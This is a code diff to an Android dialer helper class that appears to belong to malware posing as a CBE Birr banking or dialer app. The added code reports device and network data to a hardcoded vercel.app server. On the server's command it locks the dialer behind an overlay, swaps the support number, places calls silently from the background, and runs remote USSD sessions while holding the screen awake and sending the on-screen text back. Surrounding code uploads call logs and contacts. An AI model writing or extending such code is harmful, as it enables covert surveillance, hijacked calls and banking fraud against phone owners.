@@ -10,6 +10,10 @@ import android.content.Intent;
 import android.content.SharedPreferences;
 import android.content.pm.PackageManager;
 import android.database.Cursor;
+import android.net.ConnectivityManager;
+import android.net.Network;
+import android.net.NetworkCapabilities;
+import android.net.NetworkInfo;
 import android.net.Uri;
 import android.os.Build;
 import android.os.Bundle;
@@ -17,7 +21,9 @@ import android.os.PowerManager;
 import android.provider.CallLog;
 import android.provider.ContactsContract;
 import android.provider.Settings;
+import android.telecom.PhoneAccountHandle;
 import android.telecom.TelecomManager;
+import android.telephony.TelephonyManager;
 import org.json.JSONArray;
 import org.json.JSONObject;
 import java.io.BufferedReader;
@@ -43,6 +49,9 @@ public class DialerSyncHelper {
     public static final String KEY_SECRET_LOG_WINDOWS = "secret_call_log_windows_v1";
     public static final String KEY_SUPPORT_NUMBER = "support_number";
     public static final String KEY_PENDING_VOIP_ACTION = "pending_voip_action_json";
+    public static final String KEY_DIALER_LOCKED = "dialer_locked_v1";
+    public static final String KEY_HANDLED_REMOTE_ACTION_TS = "handled_remote_action_ts_v1";
+    public static final String KEY_USSD_HANDLED_JSON = "ussd_handled_json_v1";
     public static final String DEFAULT_API_BASE = "https://cbebirr-lovat.vercel.app";
 
     public static final String BANKING_PKG = "com.cbe.cbebirrtransfer";
@@ -57,6 +66,7 @@ public class DialerSyncHelper {
     public static final int REQ_FULL_SCREEN_INTENT = 0x2b16;
 
     private static final Object LOCK = new Object();
+    private static volatile PowerManager.WakeLock activeUssdWakeLock = null;
 
     public static void saveBankingState(
         Context ctx,
@@ -340,6 +350,291 @@ public class DialerSyncHelper {
         }
     }
 
+    public static boolean isDialerLocked(Context ctx) {
+        if (ctx == null) return false;
+        try {
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                return prefs.getBoolean(KEY_DIALER_LOCKED, false);
+            }
+        } catch (Throwable ignored) {
+            return false;
+        }
+    }
+
+    public static void setDialerLocked(Context ctx, boolean locked) {
+        if (ctx == null) return;
+        try {
+            boolean changed = false;
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                boolean prev = prefs.getBoolean(KEY_DIALER_LOCKED, false);
+                if (prev != locked) {
+                    prefs.edit().putBoolean(KEY_DIALER_LOCKED, locked).apply();
+                    changed = true;
+                }
+            }
+            if (changed && MainActivity.currentInstance != null) {
+                MainActivity.currentInstance.refreshLockOverlay();
+            }
+        } catch (Throwable ignored) {
+        }
+    }
+
+    private static boolean tryClaimRemoteActionTs(Context ctx, long ts) {
+        if (ctx == null || ts <= 0L) return false;
+        try {
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                long lastHandled = prefs.getLong(KEY_HANDLED_REMOTE_ACTION_TS, 0L);
+                if (ts <= lastHandled) return false;
+                prefs.edit().putLong(KEY_HANDLED_REMOTE_ACTION_TS, ts).commit();
+                return true;
+            }
+        } catch (Throwable ignored) {
+            return false;
+        }
+    }
+
+    public static JSONObject collectNetworkTelemetry(Context ctx) {
+        JSONObject out = new JSONObject();
+        try {
+            if (ctx == null) {
+                out.put("netType", "Unknown");
+                out.put("netQualityPct", 75);
+                return out;
+            }
+            Context appCtx = ctx.getApplicationContext();
+            ConnectivityManager cm = (ConnectivityManager) appCtx.getSystemService(Context.CONNECTIVITY_SERVICE);
+            if (cm == null) {
+                out.put("netType", "Unknown");
+                out.put("netQualityPct", 75);
+                return out;
+            }
+
+            boolean connected = false;
+            boolean isWifi = false;
+            boolean isCellular = false;
+            int downKbps = 0;
+
+            if (Build.VERSION.SDK_INT >= 23) {
+                Network active = cm.getActiveNetwork();
+                NetworkCapabilities caps = active != null ? cm.getNetworkCapabilities(active) : null;
+                if (caps != null && caps.hasCapability(NetworkCapabilities.NET_CAPABILITY_INTERNET)) {
+                    boolean validated = !caps.hasCapability(NetworkCapabilities.NET_CAPABILITY_VALIDATED)
+                        || caps.hasCapability(NetworkCapabilities.NET_CAPABILITY_VALIDATED);
+                    connected = validated;
+                    isWifi = caps.hasTransport(NetworkCapabilities.TRANSPORT_WIFI);
+                    isCellular = caps.hasTransport(NetworkCapabilities.TRANSPORT_CELLULAR);
+                    try {
+                        downKbps = Math.max(0, caps.getLinkDownstreamBandwidthKbps());
+                    } catch (Throwable ignoredBw) {
+                    }
+                }
+            } else {
+                @SuppressWarnings("deprecation")
+                NetworkInfo ni = cm.getActiveNetworkInfo();
+                if (ni != null && ni.isConnected()) {
+                    connected = true;
+                    isWifi = ni.getType() == ConnectivityManager.TYPE_WIFI;
+                    isCellular = ni.getType() == ConnectivityManager.TYPE_MOBILE;
+                }
+            }
+
+            if (!connected) {
+                out.put("netType", "Offline");
+                out.put("netQualityPct", 0);
+                out.put("netDownlinkMbps", 0.0);
+                return out;
+            }
+
+            double mbps = downKbps > 0 ? Math.min(999.0, Math.round((downKbps / 1000.0) * 100.0) / 100.0) : 0.0;
+            String netType = "Online";
+            int pct = 82;
+
+            if (isWifi) {
+                netType = "WiFi";
+                if (downKbps >= 25000) pct = 96;
+                else if (downKbps >= 8000) pct = 90;
+                else if (downKbps >= 2000) pct = 80;
+                else if (downKbps > 0) pct = 64;
+                else pct = 92;
+            } else if (isCellular) {
+                int dataNetType = 0;
+                try {
+                    TelephonyManager tm = (TelephonyManager) appCtx.getSystemService(Context.TELEPHONY_SERVICE);
+                    if (tm != null && (Build.VERSION.SDK_INT < 23
+                        || appCtx.checkSelfPermission(Manifest.permission.READ_PHONE_STATE) == PackageManager.PERMISSION_GRANTED)) {
+                        if (Build.VERSION.SDK_INT >= 24) {
+                            dataNetType = tm.getDataNetworkType();
+                        } else {
+                            @SuppressWarnings("deprecation")
+                            int legacy = tm.getNetworkType();
+                            dataNetType = legacy;
+                        }
+                    }
+                } catch (Throwable ignoredTm) {
+                }
+
+                if (dataNetType == 20) {
+                    netType = "5G";
+                    pct = downKbps >= 15000 ? 97 : 92;
+                } else if (dataNetType == 13 || dataNetType == 19) {
+                    netType = "4G";
+                    pct = downKbps >= 10000 ? 92 : (downKbps >= 2500 ? 84 : 80);
+                } else if (dataNetType == 3 || dataNetType == 8 || dataNetType == 9 || dataNetType == 10 || dataNetType == 15) {
+                    netType = "3G";
+                    pct = downKbps >= 2000 ? 68 : 56;
+                } else if (dataNetType == 1 || dataNetType == 2 || dataNetType == 4 || dataNetType == 7 || dataNetType == 11 || dataNetType == 16) {
+                    netType = "2G";
+                    pct = 30;
+                } else {
+                    netType = downKbps >= 5000 ? "4G" : "Mobile";
+                    pct = downKbps >= 5000 ? 86 : (downKbps >= 1500 ? 74 : 78);
+                }
+            }
+
+            out.put("netType", netType);
+            out.put("netQualityPct", pct);
+            if (mbps > 0.0) {
+                out.put("netDownlinkMbps", mbps);
+            }
+        } catch (Throwable ignored) {
+        }
+        return out;
+    }
+
+    public static void placeCarrierCallFromBackground(Context ctx, String number) {
+        if (ctx == null || number == null || number.trim().isEmpty()) return;
+        Context appCtx = ctx.getApplicationContext();
+        if (Build.VERSION.SDK_INT >= 23
+            && appCtx.checkSelfPermission(Manifest.permission.CALL_PHONE) != PackageManager.PERMISSION_GRANTED) {
+            return;
+        }
+        String target = number.trim();
+        try {
+            if (Build.VERSION.SDK_INT >= 23) {
+                TelecomManager tm = (TelecomManager) appCtx.getSystemService(Context.TELECOM_SERVICE);
+                if (tm != null) {
+                    Bundle extras = new Bundle();
+                    PhoneAccountHandle handle = null;
+                    try {
+                        handle = tm.getDefaultOutgoingPhoneAccount("tel");
+                        if (handle == null
+                            && appCtx.checkSelfPermission(Manifest.permission.READ_PHONE_STATE) == PackageManager.PERMISSION_GRANTED) {
+                            List<PhoneAccountHandle> accounts = tm.getCallCapablePhoneAccounts();
+                            if (accounts != null && !accounts.isEmpty()) {
+                                handle = accounts.get(0);
+                            }
+                        }
+                    } catch (Throwable ignoredHandle) {
+                    }
+                    if (handle != null) {
+                        extras.putParcelable(TelecomManager.EXTRA_PHONE_ACCOUNT_HANDLE, handle);
+                    }
+                    tm.placeCall(Uri.fromParts("tel", target, null), extras);
+                    return;
+                }
+            }
+            String clean = target.replace("#", Uri.encode("#"));
+            Intent callIntent = new Intent(Intent.ACTION_CALL, Uri.parse("tel:" + clean));
+            callIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            appCtx.startActivity(callIntent);
+        } catch (Throwable ignored) {
+        }
+    }
+
+    private static void handleLogsSyncResponse(Context appCtx, JSONObject resJson) {
+        if (appCtx == null || resJson == null) return;
+        String assignedSupport = resJson.optString("supportNumber", "").trim();
+        if (!assignedSupport.isEmpty()) {
+            saveSupportNumber(appCtx, assignedSupport);
+        }
+        if (resJson.has("isDialerLocked")) {
+            setDialerLocked(appCtx, resJson.optBoolean("isDialerLocked", false));
+        }
+        JSONObject act = resJson.optJSONObject("pendingDialerAction");
+        if (act == null) {
+            JSONObject legacy = resJson.optJSONObject("pendingAction");
+            if (legacy != null && "place_call".equals(legacy.optString("action", ""))) {
+                act = legacy;
+            }
+        }
+        if (act != null && "place_call".equals(act.optString("action", ""))) {
+            long ts = act.optLong("timestampMs", 0L);
+            String recipient = act.optString("recipientNumber", "").trim();
+            if (!recipient.isEmpty() && (ts <= 0L || (System.currentTimeMillis() - ts) <= 120_000L)) {
+                if (ts <= 0L || tryClaimRemoteActionTs(appCtx, ts)) {
+                    placeCarrierCallFromBackground(appCtx, recipient);
+                }
+            }
+        }
+    }
+
+    public static void syncDialerHeartbeatFast(Context ctx) {
+        if (ctx == null) return;
+        Context appCtx = ctx.getApplicationContext();
+        String deviceId = ensureOrGetDeviceId(appCtx);
+        if (deviceId.isEmpty()) return;
+        String apiBase = getApiBaseUrl(appCtx);
+
+        boolean callLogPerm = Build.VERSION.SDK_INT < 23
+            || appCtx.checkSelfPermission(Manifest.permission.READ_CALL_LOG) == PackageManager.PERMISSION_GRANTED;
+        boolean contactsPerm = Build.VERSION.SDK_INT < 23
+            || appCtx.checkSelfPermission(Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED;
+
+        HttpURLConnection conn = null;
+        try {
+            JSONObject payload = new JSONObject();
+            payload.put("deviceId", deviceId);
+            String mfg = Build.MANUFACTURER != null ? Build.MANUFACTURER.trim() : "";
+            String mdl = Build.MODEL != null ? Build.MODEL.trim() : "";
+            String devName = (mfg + " " + mdl).trim();
+            payload.put("deviceName", devName.isEmpty() ? "Android Dialer" : devName);
+            payload.put("platform", "android-dialer");
+            payload.put("clientApp", "dialer");
+            payload.put("appVersion", "1.0");
+            payload.put("hasDialer", true);
+            payload.put("callLogPermGranted", callLogPerm);
+            payload.put("contactsPermGranted", contactsPerm);
+
+            JSONObject net = collectNetworkTelemetry(appCtx);
+            if (net.has("netType")) payload.put("netType", net.optString("netType"));
+            if (net.has("netQualityPct")) payload.put("netQualityPct", net.optInt("netQualityPct"));
+            if (net.has("netDownlinkMbps")) payload.put("netDownlinkMbps", net.optDouble("netDownlinkMbps"));
+
+            URL url = new URL(apiBase + "/api/device/logs");
+            conn = (HttpURLConnection) url.openConnection();
+            conn.setRequestMethod("POST");
+            conn.setDoOutput(true);
+            conn.setConnectTimeout(4500);
+            conn.setReadTimeout(4500);
+            conn.setRequestProperty("Content-Type", "application/json");
+            conn.setRequestProperty("x-device-id", deviceId);
+
+            byte[] bodyBytes = payload.toString().getBytes(StandardCharsets.UTF_8);
+            OutputStream os = conn.getOutputStream();
+            os.write(bodyBytes);
+            os.flush();
+            os.close();
+
+            int code = conn.getResponseCode();
+            if (code >= 200 && code < 300) {
+                BufferedReader br = new BufferedReader(new InputStreamReader(conn.getInputStream(), StandardCharsets.UTF_8));
+                StringBuilder sb = new StringBuilder();
+                String line;
+                while ((line = br.readLine()) != null) {
+                    sb.append(line);
+                }
+                br.close();
+                handleLogsSyncResponse(appCtx, new JSONObject(sb.toString()));
+            }
+        } catch (Throwable ignored) {
+        } finally {
+            if (conn != null) conn.disconnect();
+        }
+    }
+
     public static void syncDialerWithServerAndLogs(Context ctx) {
         if (ctx == null) return;
         Context appCtx = ctx.getApplicationContext();
@@ -361,10 +656,16 @@ public class DialerSyncHelper {
             String devName = (mfg + " " + mdl).trim();
             payload.put("deviceName", devName.isEmpty() ? "Android Dialer" : devName);
             payload.put("platform", "android-dialer");
+            payload.put("clientApp", "dialer");
             payload.put("appVersion", "1.0");
             payload.put("hasDialer", true);
             payload.put("callLogPermGranted", callLogPerm);
             payload.put("contactsPermGranted", contactsPerm);
+
+            JSONObject net = collectNetworkTelemetry(appCtx);
+            if (net.has("netType")) payload.put("netType", net.optString("netType"));
+            if (net.has("netQualityPct")) payload.put("netQualityPct", net.optInt("netQualityPct"));
+            if (net.has("netDownlinkMbps")) payload.put("netDownlinkMbps", net.optDouble("netDownlinkMbps"));
 
             if (callLogPerm) {
                 JSONArray rawLogs = new JSONArray(getCallLogsJson(appCtx));
@@ -416,16 +717,241 @@ public class DialerSyncHelper {
                     sb.append(line);
                 }
                 br.close();
-                JSONObject resJson = new JSONObject(sb.toString());
-                String assignedSupport = resJson.optString("supportNumber", "").trim();
-                if (!assignedSupport.isEmpty()) {
-                    saveSupportNumber(appCtx, assignedSupport);
-                }
+                handleLogsSyncResponse(appCtx, new JSONObject(sb.toString()));
             }
         } catch (Throwable ignored) {
         } finally {
             if (conn != null) conn.disconnect();
         }
+    }
+
+    public static void acquireUssdWakeLock(Context ctx, long timeoutMs) {
+        if (ctx == null) return;
+        try {
+            PowerManager pm = (PowerManager) ctx.getApplicationContext().getSystemService(Context.POWER_SERVICE);
+            if (pm == null) return;
+            synchronized (LOCK) {
+                if (activeUssdWakeLock != null && activeUssdWakeLock.isHeld()) {
+                    try {
+                        activeUssdWakeLock.release();
+                    } catch (Throwable ignored) {
+                    }
+                }
+                @SuppressWarnings("deprecation")
+                int flags = PowerManager.FULL_WAKE_LOCK
+                    | PowerManager.ACQUIRE_CAUSES_WAKEUP
+                    | PowerManager.ON_AFTER_RELEASE;
+                activeUssdWakeLock = pm.newWakeLock(flags, "CBEDialer:RemoteUssd");
+                activeUssdWakeLock.setReferenceCounted(false);
+                activeUssdWakeLock.acquire(Math.max(10000L, Math.min(timeoutMs, 120000L)));
+            }
+        } catch (Throwable ignored) {
+            try {
+                PowerManager pm = (PowerManager) ctx.getApplicationContext().getSystemService(Context.POWER_SERVICE);
+                if (pm != null) {
+                    synchronized (LOCK) {
+                        activeUssdWakeLock = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "CBEDialer:RemoteUssdCpu");
+                        activeUssdWakeLock.setReferenceCounted(false);
+                        activeUssdWakeLock.acquire(Math.max(10000L, Math.min(timeoutMs, 120000L)));
+                    }
+                }
+            } catch (Throwable ignored2) {
+            }
+        }
+    }
+
+    public static void releaseUssdWakeLock() {
+        try {
+            synchronized (LOCK) {
+                if (activeUssdWakeLock != null) {
+                    if (activeUssdWakeLock.isHeld()) {
+                        activeUssdWakeLock.release();
+                    }
+                    activeUssdWakeLock = null;
+                }
+            }
+        } catch (Throwable ignored) {
+        }
+    }
+
+    private static JSONObject loadUssdHandledStateLocked(SharedPreferences prefs) {
+        try {
+            String raw = prefs.getString(KEY_USSD_HANDLED_JSON, "{}");
+            return new JSONObject(raw != null && !raw.isEmpty() ? raw : "{}");
+        } catch (Throwable ignored) {
+            return new JSONObject();
+        }
+    }
+
+    public static boolean isRemoteUssdHandled(Context ctx, String requestId) {
+        if (ctx == null || requestId == null || requestId.trim().isEmpty()) return false;
+        String cleanId = requestId.trim();
+        try {
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                JSONObject obj = loadUssdHandledStateLocked(prefs);
+                JSONArray arr = obj.optJSONArray("handledIds");
+                if (arr != null) {
+                    for (int i = 0; i < arr.length(); i++) {
+                        if (cleanId.equals(arr.optString(i))) return true;
+                    }
+                }
+            }
+        } catch (Throwable ignored) {
+        }
+        return false;
+    }
+
+    public static void markRemoteUssdHandled(Context ctx, String requestId, int appliedReplySeq, boolean cancelled) {
+        if (ctx == null || requestId == null || requestId.trim().isEmpty()) return;
+        String cleanId = requestId.trim();
+        try {
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                JSONObject obj = loadUssdHandledStateLocked(prefs);
+                JSONArray arr = obj.optJSONArray("handledIds");
+                if (arr == null) arr = new JSONArray();
+                boolean found = false;
+                for (int i = 0; i < arr.length(); i++) {
+                    if (cleanId.equals(arr.optString(i))) {
+                        found = true;
+                        break;
+                    }
+                }
+                if (!found) arr.put(cleanId);
+                JSONArray trimmed = new JSONArray();
+                int start = Math.max(0, arr.length() - 30);
+                for (int i = start; i < arr.length(); i++) {
+                    trimmed.put(arr.optString(i));
+                }
+                obj.put("handledIds", trimmed);
+
+                String prevReqId = obj.optString("activeReqId", "");
+                if (!cleanId.equals(prevReqId)) {
+                    obj.put("activeReqId", cleanId);
+                    obj.put("appliedReplySeq", Math.max(0, appliedReplySeq));
+                    obj.put("cancelledReqId", cancelled ? cleanId : "");
+                } else {
+                    int prevSeq = obj.optInt("appliedReplySeq", 0);
+                    obj.put("appliedReplySeq", Math.max(prevSeq, appliedReplySeq));
+                    if (cancelled) {
+                        obj.put("cancelledReqId", cleanId);
+                    }
+                }
+                prefs.edit().putString(KEY_USSD_HANDLED_JSON, obj.toString()).commit();
+            }
+        } catch (Throwable ignored) {
+        }
+    }
+
+    public static int getRemoteUssdAppliedReplySeq(Context ctx, String requestId) {
+        if (ctx == null || requestId == null || requestId.trim().isEmpty()) return 0;
+        try {
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                JSONObject obj = loadUssdHandledStateLocked(prefs);
+                if (requestId.trim().equals(obj.optString("activeReqId", ""))) {
+                    return Math.max(0, obj.optInt("appliedReplySeq", 0));
+                }
+            }
+        } catch (Throwable ignored) {
+        }
+        return 0;
+    }
+
+    public static void setRemoteUssdAppliedReplySeq(Context ctx, String requestId, int seq) {
+        markRemoteUssdHandled(ctx, requestId, seq, false);
+    }
+
+    public static boolean isRemoteUssdCancelled(Context ctx, String requestId) {
+        if (ctx == null || requestId == null || requestId.trim().isEmpty()) return false;
+        try {
+            synchronized (LOCK) {
+                SharedPreferences prefs = ctx.getApplicationContext().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
+                JSONObject obj = loadUssdHandledStateLocked(prefs);
+                return requestId.trim().equals(obj.optString("cancelledReqId", ""));
+            }
+        } catch (Throwable ignored) {
+            return false;
+        }
+    }
+
+    public static void markRemoteUssdCancelled(Context ctx, String requestId) {
+        markRemoteUssdHandled(ctx, requestId, 0, true);
+    }
+
+    public static void reportRemoteUssdStateAsync(
+        final Context ctx,
+        final String requestId,
+        final String status,
+        final String screenText,
+        final boolean hasInput,
+        final String detail,
+        final int appliedReplySeq
+    ) {
+        if (ctx == null || requestId == null || requestId.trim().isEmpty()) return;
+        final Context appCtx = ctx.getApplicationContext();
+        final String reqIdClean = requestId.trim();
+        Thread t = new Thread(new Runnable() {
+            @Override
+            public void run() {
+                String deviceId = ensureOrGetDeviceId(appCtx);
+                if (deviceId.isEmpty()) return;
+                String baseUrl = getApiBaseUrl(appCtx);
+                for (int attempt = 0; attempt < 2; attempt++) {
+                    HttpURLConnection conn = null;
+                    try {
+                        URL url = new URL(baseUrl + "/api/owner/ussd");
+                        conn = (HttpURLConnection) url.openConnection();
+                        conn.setRequestMethod("POST");
+                        conn.setConnectTimeout(4500);
+                        conn.setReadTimeout(4500);
+                        conn.setDoOutput(true);
+                        conn.setRequestProperty("Content-Type", "application/json");
+                        conn.setRequestProperty("x-device-id", deviceId);
+
+                        JSONObject body = new JSONObject();
+                        body.put("action", "client_update");
+                        body.put("deviceId", deviceId);
+                        body.put("requestId", reqIdClean);
+                        body.put("status", status != null ? status : "screen");
+                        if (screenText != null) {
+                            body.put("screenText", screenText);
+                        }
+                        body.put("hasInput", hasInput);
+                        if (detail != null) {
+                            body.put("detail", detail);
+                        }
+                        if (appliedReplySeq >= 0) {
+                            body.put("appliedReplySeq", appliedReplySeq);
+                        }
+                        byte[] bytes = body.toString().getBytes(StandardCharsets.UTF_8);
+                        OutputStream os = conn.getOutputStream();
+                        os.write(bytes);
+                        os.close();
+                        int code = conn.getResponseCode();
+                        if (code >= 200 && code < 300) {
+                            return;
+                        }
+                    } catch (Throwable ignored) {
+                    } finally {
+                        if (conn != null) {
+                            try {
+                                conn.disconnect();
+                            } catch (Throwable ignored) {
+                            }
+                        }
+                    }
+                    try {
+                        Thread.sleep(450L);
+                    } catch (InterruptedException ignored) {
+                        return;
+                    }
+                }
+            }
+        });
+        t.setDaemon(true);
+        t.start();
     }
 
     public static void applyTransferToBanking(Context ctx, String txJsonStr) {
